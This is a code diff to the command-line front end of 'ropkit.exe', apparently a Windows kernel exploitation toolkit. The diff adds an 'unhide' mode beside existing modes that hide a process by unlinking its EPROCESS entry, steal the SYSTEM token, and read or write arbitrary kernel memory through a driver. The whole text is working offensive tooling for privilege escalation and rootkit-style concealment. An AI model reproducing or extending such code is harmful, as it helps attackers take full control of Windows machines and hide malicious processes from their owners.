@@ -13,7 +13,8 @@ int main(int argc, char** argv) {
     if (argc < 2) {
         printf("Call like so: ropkit.exe mode value. Curent modes:\n");
         printf("dummy. Creates a dummy process, wip\n");
-        printf("hide pid. will hide a process given a pid using eprocesstree. \n");
+        printf("hide pid. will hide a process given a pid using eprocesstree. unhide before u close it.\n");
+        printf("unhide pid. will fix a process hidden before. need to this before you end this process.\n");
         printf("upgrade pid. gives u system token\n");
         printf("upaddr address. gives u system token. req if you already hid the process. Take the token printed after hiding. \n");
         printf("read address. reads an address. \n");
@@ -38,8 +39,13 @@ int main(int argc, char** argv) {
         int pid = stoi(argv[2]);
         printf("[+] If you are going to upgrade token, ensure you use upaddr with the following address.\n");
         UINT64 eprocess = getprocessbypid(driver, pid);
-        printf("eprocess base address of pid: %llx \n", eprocess);
+        printf("patch by running: .\\ropkit.exe unhide %llx\n", eprocess);
         hideprocessbypid(driver, pid);
+    }
+    else if (mode == "unhide" && argc == 3) { //this is totally just a double write lol.
+        UINT64 addr = stoull(argv[2], nullptr, 16);
+        unhidebyaddr(driver, addr);
+        printf("patched! \n");
     }
 
     else if (mode == "upgrade" && argc == 3) {
@@ -65,8 +71,8 @@ int main(int argc, char** argv) {
     }
 
     else if (mode == "write" && argc == 4) {
-        uint64_t addr = stoull(argv[2], nullptr, 16);
-        UINT64 val = std::stoull(argv[3], nullptr, 16);
+        UINT64 addr = stoull(argv[2], nullptr, 16);
+        UINT64 val = stoull(argv[3], nullptr, 16);
         driver.Write(addr, val);
         printf("[+] Wrote %llx to %llx\n", val, addr);
     }
